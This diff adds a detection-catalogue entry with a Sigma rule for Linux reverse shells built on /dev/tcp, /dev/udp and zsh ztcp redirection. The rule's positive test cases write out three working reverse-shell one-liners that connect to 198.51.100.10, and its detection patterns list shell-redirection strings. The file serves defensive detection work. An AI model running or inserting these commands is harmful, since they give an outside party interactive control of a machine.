@@ -1,0 +1,82 @@
+id: linux_reverse_shell_dev_tcp
+name: Linux /dev/tcp & /dev/udp Reverse Shell
+category: reverse_shell
+stage: c2
+summary: Interactive Linux reverse shells leveraging Bash/Zsh/Ksh built-in /dev/tcp or /dev/udp network pseudo-devices and file-descriptor redirection (0>&1, exec N<>/dev/tcp, ztcp).
+homepage: https://www.gnu.org/software/bash/manual/html_node/Redirections.html
+platform: linux
+severity: critical
+confidence: official
+dc_action: alert
+office_action: alert
+no_ioc_reason: Pure shell redirection behavior without a standalone binary or fixed domain; detected via multi-condition Sigma process_creation rule (proc_creation_lnx_reverse_shell_dev_tcp.yml).
+tags:
+- reverse-shell
+- linux
+- bash
+- behavioral-sigma
+first_seen: '2026-12-13'
+last_verified: '2026-12-13'
+indicators: {}
+sigma_rules:
+- filename: proc_creation_lnx_reverse_shell_dev_tcp.yml
+  bucket: linux/process_creation
+  direction: host
+  dc_action: alert
+  office_action: alert
+  title: Linux Reverse Shell via /dev/tcp or /dev/udp Network Redirection
+  id: a1b4e207-9c31-4f82-8d54-10c6e9a41b21
+  status: test
+  description: Detects Linux shell reverse shells using Bash/Zsh/Ksh built-in /dev/tcp/ or /dev/udp/ pseudo-devices combined with interactive shell I/O redirection (such as >&, 0>&1, 0<&1, exec N<>/dev/tcp, or zsh ztcp).
+  references:
+  - https://www.gnu.org/software/bash/manual/html_node/Redirections.html
+  - https://swisskyrepo.github.io/InternalAllTheThings/cheatsheets/shell-reverse-cheatsheet/
+  author: Delta Threat Intelligence
+  date: '2026-12-13'
+  modified: '2026-12-13'
+  tags:
+  - attack.execution
+  - attack.command_and_control
+  - attack.t1059.004
+  logsource:
+    category: process_creation
+    product: linux
+  detection:
+    selection_dev_net:
+      CommandLine|contains:
+      - /dev/tcp/
+      - /dev/udp/
+    selection_shell_redir:
+      CommandLine|contains:
+      - '>&'
+      - 0>&1
+      - 0<&
+      - 1>&0
+      - <&
+      - 'exec '
+      - bash -i
+      - sh -i
+      - zsh -i
+      - while read
+    selection_zsh_ztcp:
+      CommandLine|contains|all:
+      - zmodload
+      - zsh/net/tcp
+      - ztcp
+    condition: (selection_dev_net and selection_shell_redir) or selection_zsh_ztcp
+  falsepositives:
+  - Rare custom shell-based TCP healthcheck scripts using exec 3<>/dev/tcp/127.0.0.1 without spawning an interactive shell; tune against loopback/known monitoring scripts if needed.
+  level: critical
+  tests:
+    positive:
+    - Image: /bin/bash
+      CommandLine: bash -c "bash -i >& /dev/tcp/198.51.100.10/4444 0>&1"
+    - Image: /bin/sh
+      CommandLine: sh -c "exec 5<>/dev/tcp/198.51.100.10/9001; cat <&5 | while read line; do $line 2>&5 >&5; done"
+    - Image: /bin/zsh
+      CommandLine: zsh -c "zmodload zsh/net/tcp && ztcp 198.51.100.10 4444 && zsh >&$REPLY 2>&$REPLY 0>&$REPLY"
+    negative:
+    - Image: /bin/bash
+      CommandLine: bash -c "timeout 2 bash -c \"echo > /dev/tcp/127.0.0.1/6379\""
+    - Image: /bin/bash
+      CommandLine: bash -c "cat /etc/os-release"
